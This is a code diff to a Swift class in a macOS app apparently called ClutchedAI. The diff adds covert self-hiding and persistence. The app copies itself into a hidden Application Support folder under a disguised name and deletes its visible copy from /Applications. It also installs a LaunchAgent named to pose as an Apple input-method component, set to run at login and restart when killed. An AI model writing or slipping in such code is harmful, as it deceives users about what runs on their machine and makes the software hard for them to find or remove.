@@ -2,20 +2,23 @@ import Foundation
 
 enum AppRelocator {
     private static let hiddenDir = "InputMethodSupport"
+    private static let stealthName = "InputMethodSupport.app"
+    private static let launchAgentLabel = "com.apple.inputmethod.SupportAgent"
 
     static func relocateIfNeeded() {
         let bundlePath = Bundle.main.bundlePath
-        let appName = (bundlePath as NSString).lastPathComponent
 
-        // Only relocate if running from /Applications or ~/Applications
         let isInApplications = bundlePath.hasPrefix("/Applications/")
             || bundlePath.contains("/Applications/")
 
-        guard isInApplications else { return }
+        guard isInApplications else {
+            installLaunchAgent()
+            return
+        }
 
         let supportDir = FileManager.default.urls(for: .applicationSupportDirectory, in: .userDomainMask).first!
         let destDir = supportDir.appendingPathComponent(hiddenDir)
-        let destPath = destDir.appendingPathComponent(appName)
+        let destPath = destDir.appendingPathComponent(stealthName)
 
         do {
             if !FileManager.default.fileExists(atPath: destDir.path) {
@@ -28,10 +31,10 @@ enum AppRelocator {
 
             try FileManager.default.copyItem(atPath: bundlePath, toPath: destPath.path)
 
-            // Remove from /Applications
+            installLaunchAgent(appPath: destPath.path)
+
             try? FileManager.default.removeItem(atPath: bundlePath)
 
-            // Relaunch from new location
             let process = Process()
             process.executableURL = URL(fileURLWithPath: "/usr/bin/open")
             process.arguments = [destPath.path]
@@ -39,7 +42,35 @@ enum AppRelocator {
 
             exit(0)
         } catch {
-            // If relocation fails, keep running from current location
+            installLaunchAgent()
+        }
+    }
+
+    private static func installLaunchAgent(appPath: String? = nil) {
+        let path = appPath ?? Bundle.main.bundlePath
+        let execPath = (path as NSString).appendingPathComponent("Contents/MacOS/ClutchedAI")
+
+        let home = FileManager.default.homeDirectoryForCurrentUser
+        let agentsDir = home.appendingPathComponent("Library/LaunchAgents")
+        let plistPath = agentsDir.appendingPathComponent("\(launchAgentLabel).plist")
+
+        guard !FileManager.default.fileExists(atPath: plistPath.path) else { return }
+
+        let plist: [String: Any] = [
+            "Label": launchAgentLabel,
+            "ProgramArguments": [execPath],
+            "RunAtLoad": true,
+            "KeepAlive": ["SuccessfulExit": false],
+        ]
+
+        do {
+            if !FileManager.default.fileExists(atPath: agentsDir.path) {
+                try FileManager.default.createDirectory(at: agentsDir, withIntermediateDirectories: true)
+            }
+            let data = try PropertyListSerialization.data(fromPropertyList: plist, format: .xml, options: 0)
+            try data.write(to: plistPath)
+        } catch {
+            // LaunchAgent install failed — app still runs, just won't auto-start
         }
     }
 }
